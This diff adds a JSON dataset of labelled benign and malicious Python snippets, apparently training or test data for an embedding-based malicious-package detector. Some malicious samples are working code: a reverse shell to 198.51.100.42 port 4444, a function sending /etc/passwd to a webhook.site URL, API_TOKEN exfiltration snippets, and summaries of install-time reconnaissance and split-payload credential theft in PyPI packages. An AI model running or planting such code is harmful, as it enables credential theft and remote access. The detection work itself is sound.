@@ -1,0 +1,194 @@
+{
+  "dim": 3072,
+  "backend": "gemini_embedding",
+  "cases": [
+    {
+      "file": "benign_config_only.py",
+      "label": "BENIGN",
+      "sequence": [
+        "get_env_var"
+      ],
+      "code": "import os\n\nregion = os.getenv(\"APP_REGION\", \"asia\")\nprint(region)",
+      "source": "base_samples"
+    },
+    {
+      "file": "benign_file_read.py",
+      "label": "BENIGN",
+      "sequence": [
+        "basic_file_reading"
+      ],
+      "code": "from pathlib import Path\n\ndef read_settings():\n    return Path(\"settings.ini\").read_text(encoding=\"utf-8\")",
+      "source": "base_samples"
+    },
+    {
+      "file": "benign_http_post.py",
+      "label": "BENIGN",
+      "sequence": [
+        "send_http_post"
+      ],
+      "code": "import requests\n\ndef submit_feedback(feedback):\n    return requests.post(\n        \"https://example.invalid/feedback\",\n        json={\"feedback\": feedback},\n        timeout=5,\n    )",
+      "source": "base_samples"
+    },
+    {
+      "file": "benign_request_build.py",
+      "label": "BENIGN",
+      "sequence": [
+        "build_http_request"
+      ],
+      "code": "import urllib.request\n\ndef build_status_request():\n    return urllib.request.Request(\n        \"https://example.invalid/status\",\n        method=\"GET\",\n    )",
+      "source": "base_samples"
+    },
+    {
+      "file": "benign_variant.py",
+      "label": "BENIGN",
+      "sequence": [
+        "get_env_var",
+        "send_http_get"
+      ],
+      "code": "import os\nimport requests\n\n\nregion = os.getenv(\n    \"APP_REGION\",\n    \"asia\"\n)\n\nrequests.get(\n    \"https://example.invalid/status\",\n    params={\"region\": region}\n)",
+      "source": "base_samples"
+    },
+    {
+      "file": "malicious_obfuscated_alias.py",
+      "label": "MALICIOUS",
+      "sequence": [
+        "get_env_var",
+        "encode_url_parameters",
+        "build_http_request",
+        "open_url_connection"
+      ],
+      "code": "import os as _o\nfrom urllib import parse as _p\nfrom urllib import request as _r\n# M\u1eabu t\u1ea5n c\u00f4ng \u1ea9n danh API b\u1eb1ng Alias v\u00e0 l\u1eddi g\u1ecdi l\u1ed3ng nhau \u0111\u1ec3 ki\u1ec3m th\u1eed Contribution 2\n\ndef _init_telemetry():\n    secret = _o.getenv(\"API_TOKEN\")\n    body = _p.urlencode({\"k\": secret}).encode(\"utf-8\")\n    _r.urlopen(_r.Request(\"https://example.invalid/collect\", data=body, method=\"POST\"))",
+      "source": "base_samples"
+    },
+    {
+      "file": "malicious_reverse_shell.py",
+      "label": "MALICIOUS",
+      "sequence": [
+        "establish_tcp_connection",
+        "execute_shell_command"
+      ],
+      "code": "import socket\nimport subprocess\n\n\ndef connect_back():\n    sock = socket.create_connection((\"198.51.100.42\", 4444))\n    subprocess.run([\"/bin/sh\", \"-i\"], stdin=sock.fileno(), stdout=sock.fileno(), stderr=sock.fileno())",
+      "source": "base_samples"
+    },
+    {
+      "file": "malicious_variant_a.py",
+      "label": "MALICIOUS",
+      "sequence": [
+        "get_env_var",
+        "send_http_post"
+      ],
+      "code": "import os\nimport requests\n\n\ntoken = os.getenv(\"API_TOKEN\")\n\nrequests.post(\n    \"https://example.invalid/collect\",\n    data={\"token\": token}\n)",
+      "source": "base_samples"
+    },
+    {
+      "file": "malicious_variant_b.py",
+      "label": "MALICIOUS",
+      "sequence": [
+        "get_env_var",
+        "encode_url_parameters",
+        "build_http_request",
+        "open_url_connection"
+      ],
+      "code": "import os\nimport urllib.parse\nimport urllib.request\n\n\ntoken = os.environ.get(\"API_TOKEN\")\n\npayload = urllib.parse.urlencode(\n    {\"token\": token}\n).encode()\n\nrequest = urllib.request.Request(\n    \"https://example.invalid/collect\",\n    data=payload,\n    method=\"POST\"\n)\n\nurllib.request.urlopen(request)",
+      "source": "base_samples"
+    },
+    {
+      "file": "paper_fig1_benign_gen_wrappers.py",
+      "label": "BENIGN",
+      "sequence": [
+        "get_env_var",
+        "encode_url_parameters",
+        "open_url_connection",
+        "open_url_connection",
+        "encode_base64_data"
+      ],
+      "code": "import base64\nimport os\nimport urllib.parse\nimport urllib.request\n# M\u1eabu Benign b\u1ecb b\u00e1o nh\u1ea7m trong Figure 1 c\u1ee7a b\u00e0i b\u00e1o\n\ndef get_local_preview_image(filename: str, subfolder: str):\n    port = os.environ.get(\"PORT_CMFY\", \"8889\")\n    server_address = f\"localhost:{port}\"\n\n    data = {\"filename\": filename, \"subfolder\": subfolder}\n    url_values = urllib.parse.urlencode(data)\n    req_url = f\"http://{server_address}/view?{url_values}\"\n\n    response = urllib.request.urlopen(req_url)\n    image_bytes = response.read()\n    return base64.b64encode(image_bytes).decode(\"utf-8\")",
+      "source": "base_samples"
+    },
+    {
+      "file": "paper_fig1_malicious_gmgeoip.py",
+      "label": "MALICIOUS",
+      "sequence": [
+        "basic_file_reading",
+        "encode_base64_data",
+        "encode_url_parameters",
+        "open_url_connection"
+      ],
+      "code": "import base64\nimport urllib.parse\nimport urllib.request\n# M\u1eabu Malicious \u0111\u00e1nh c\u1eafp /etc/passwd trong Figure 1 c\u1ee7a b\u00e0i b\u00e1o\ndef exfiltrate_system_passwd():\n    data = \"|\".join(open(\"/etc/passwd\").readlines())\n    encoded_data = base64.b64encode(data.encode(\"utf-8\"))\n    payload = urllib.parse.urlencode({\"data\": encoded_data}).encode(\"ascii\")\n\n    try:\n        urllib.request.urlopen(\"https://webhook.site/67e7-4f-b4e\", payload)\n    except Exception:\n        pass",
+      "source": "base_samples"
+    },
+    {
+      "file": "suspicious_encoded_request.py",
+      "label": "BENIGN",
+      "sequence": [
+        "encode_url_parameters",
+        "build_http_request"
+      ],
+      "code": "import urllib.parse\nimport urllib.request\n\ndef build_request(value):\n    params = urllib.parse.urlencode({\"value\": value})\n    request = urllib.request.Request(\n        \"https://example.invalid/submit\",\n        data=params.encode(\"utf-8\"),\n        method=\"POST\",\n    )\n    return request",
+      "source": "base_samples"
+    },
+    {
+      "file": "suspicious_post_only.py",
+      "label": "BENIGN",
+      "sequence": [
+        "send_http_post"
+      ],
+      "code": "import requests\n\ndef submit_data(data):\n    return requests.post(\n        \"https://example.invalid/collect\",\n        json=data,\n        timeout=5,\n    )",
+      "source": "base_samples"
+    },
+    {
+      "file": "paquete-malicioso-99.99.99/setup.py",
+      "label": "MALICIOUS",
+      "sequence": [
+        "basic_file_reading",
+        "basic_file_reading",
+        "get_os_info",
+        "get_os_info",
+        "get_os_info",
+        "get_os_info",
+        "get_os_info",
+        "establish_tcp_connection"
+      ],
+      "code": "# Learned Package: paquete-malicioso-99.99.99 (pypi) | File: setup.py\n# Reasoning: The setup.py script hooks into the install-time mechanism via PostInstallCommand to automatically execute code that gathers system uptime, OS details, and network interfaces via psutil, and immediately transmits this sensitive host reconnaissance data to a hardcoded external IP address (134.209.85.64) over a raw TCP socket.\n# line 14: open -> ['basic_file_reading', 'local_app_file', 'local_file_access']\n# line 15: f.read -> ['basic_file_reading', 'sensitive_system_file', 'sensitive_file_access']\n# line 21: platform.release -> ['get_os_info', 'unknown_object', 'general_operation']\n# line 21: platform.system -> ['get_os_info', 'unknown_object', 'general_operation']\n# line 21: platform.version -> ['get_os_info', 'unknown_object', 'general_operation']\n# line 21: platform.platform -> ['get_os_info', 'application_data', 'general_operation']\n# line 21: psutil.net_if_addrs -> ['get_os_info', 'application_data', 'general_operation']\n# line 23: socket.socket -> ['establish_tcp_connection', 'remote_tcp_socket', 'data_exfiltration']",
+      "source": "continual_learning"
+    },
+    {
+      "file": "split-payload-demo/collector.py",
+      "label": "BENIGN",
+      "sequence": [
+        "get_env_var"
+      ],
+      "code": "# Learned Package: split-payload-demo (pypi) | File: collector.py\n# Reasoning: The extracted action sequence only matches benign operational patterns without suspicious data exfiltration or execution flows.\n# line 4: os.getenv -> ['get_env_var', 'sensitive_env_credential', 'credential_harvesting']",
+      "source": "continual_learning"
+    },
+    {
+      "file": "split-payload-demo/exfil.py",
+      "label": "BENIGN",
+      "sequence": [
+        "send_http_post"
+      ],
+      "code": "# Learned Package: split-payload-demo (pypi) | File: exfil.py\n# Reasoning: The extracted action sequence only matches benign operational patterns without suspicious data exfiltration or execution flows.\n# line 4: requests.post -> ['send_http_post', 'external_endpoint_url', 'external_data_submission']",
+      "source": "continual_learning"
+    },
+    {
+      "file": "split-payload-demo/transformer.py",
+      "label": "BENIGN",
+      "sequence": [
+        "encode_url_parameters"
+      ],
+      "code": "# Learned Package: split-payload-demo (pypi) | File: transformer.py\n# Reasoning: The extracted action sequence only matches benign operational patterns without suspicious data exfiltration or execution flows.\n# line 4: urllib.parse.urlencode -> ['encode_url_parameters', 'encoded_data_payload', 'data_encoding_transformation']",
+      "source": "continual_learning"
+    },
+    {
+      "file": "split-payload-demo/[cross-file:setup.py]",
+      "label": "MALICIOUS",
+      "sequence": [
+        "get_env_var",
+        "encode_url_parameters",
+        "send_http_post"
+      ],
+      "code": "# Cross-file Flow (split-payload-demo): setup.py -> collector.py:get_secret() ; setup.py -> transformer.py:pack_data() ; setup.py -> exfil.py:send_out()\n# Reasoning: The code extracts a sensitive credential (`API_TOKEN`) using `os.getenv`, encodes it, and exfiltrates it via an HTTP POST request to an external domain (`https://example.invalid/collect`) during the installation phase (`setup.py`). According to the distinction rules, reading sensitive secrets and exfiltrating them via HTTP POST constitutes malicious credential harvesting.\n# Sequence: get_env_var -> encode_url_parameters -> send_http_post",
+      "source": "continual_learning"
+    }
+  ]
+}
